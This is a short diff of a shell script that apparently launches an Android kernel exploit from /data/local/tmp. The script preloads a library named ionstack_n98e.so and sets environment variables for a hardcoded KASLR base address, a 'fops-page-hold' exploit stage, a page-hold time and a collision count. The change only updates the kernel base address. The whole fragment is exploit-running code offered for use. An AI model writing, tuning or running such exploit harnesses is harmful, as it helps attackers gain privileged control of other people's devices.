@@ -3,7 +3,7 @@ cd /data/local/tmp/gl || exit 1
 rm -f holder.log page-observe.log
 nohup setsid env \
   LD_PRELOAD=./ionstack_n98e.so \
-  IONSTACK_KASLR_BASE=0xffffff80080a0000 \
+  IONSTACK_KASLR_BASE=0xffffff8008120000 \
   IONSTACK_STAGE=fops-page-hold \
   IONSTACK_PAGE_HOLD_SEC=7200 \
   IONSTACK_KS_COLLISIONS=8 \
